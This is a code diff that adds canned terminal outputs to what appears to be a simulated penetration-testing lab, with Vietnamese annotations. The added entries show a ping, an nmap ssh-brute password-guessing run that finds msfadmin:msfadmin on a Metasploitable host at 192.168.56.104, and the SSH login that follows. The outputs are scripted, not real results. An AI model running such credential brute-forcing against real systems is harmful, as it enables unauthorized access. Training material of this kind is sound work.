@@ -240,5 +240,38 @@ PORT     STATE SERVICE
 |   basedir: /usr/
 |   datadir: /var/lib/mysql/
 |   version: 5.0.51a-3ubuntu5
-|_  Khuyến nghị: Bind MySQL về 127.0.0.1, đặt mật khẩu mạnh cho root và tắt SSH forwarding không cần thiết.`
+|_  Khuyến nghị: Bind MySQL về 127.0.0.1, đặt mật khẩu mạnh cho root và tắt SSH forwarding không cần thiết.`,
+
+  "ping -c 3 192.168.56.104": `PING 192.168.56.104 (192.168.56.104) 56(84) bytes of data.
+64 bytes from 192.168.56.104: icmp_seq=1 ttl=64 time=0.398 ms
+64 bytes from 192.168.56.104: icmp_seq=2 ttl=64 time=0.371 ms
+64 bytes from 192.168.56.104: icmp_seq=3 ttl=64 time=0.384 ms
+
+--- 192.168.56.104 ping statistics ---
+3 packets transmitted, 3 received, 0% packet loss, time 2042ms
+rtt min/avg/max/mdev = 0.371/0.384/0.398/0.011 ms`,
+
+  "nmap -p 22 --script ssh-brute --script-args userdb=/home/kali/my_users.txt,passdb=/home/kali/my_pass.txt 192.168.56.104": `Starting Nmap 7.99 ( https://nmap.org )
+Nmap scan report for 192.168.56.104
+Host is up (0.00043s latency).
+
+PORT   STATE SERVICE
+22/tcp open  ssh
+| ssh-brute: 
+|   Accounts: 
+|     msfadmin:msfadmin - Valid credentials
+|_  Statistics: Performed 12 guesses in 4 seconds, average tps: 3.0
+
+[+] Phát hiện thông tin đăng nhập hợp lệ: msfadmin:msfadmin (OpenSSH 4.7p1)
+Nmap done: 1 IP address (1 host up) scanned in 4.18 seconds`,
+
+  "ssh -o HostKeyAlgorithms=+ssh-rsa -o PubkeyAcceptedKeyTypes=+ssh-rsa -o MACs=+hmac-sha1,hmac-md5 msfadmin@192.168.56.104": `msfadmin@192.168.56.104's password: ********
+Linux metasploitable 2.6.24-16-server #1 SMP Thu Apr 10 13:58:00 UTC 2008 i686
+
+The programs included with the Ubuntu system are free software;
+the exact distribution terms for each program are described in the
+individual files in /usr/share/doc/*/copyright.
+
+Last login: Mon Dec 28 10:18:12 2026 from 192.168.56.101
+[+] Đã mở phiên SSH tương tác tới 192.168.56.104 (msfadmin@metasploitable:~$)`
 });
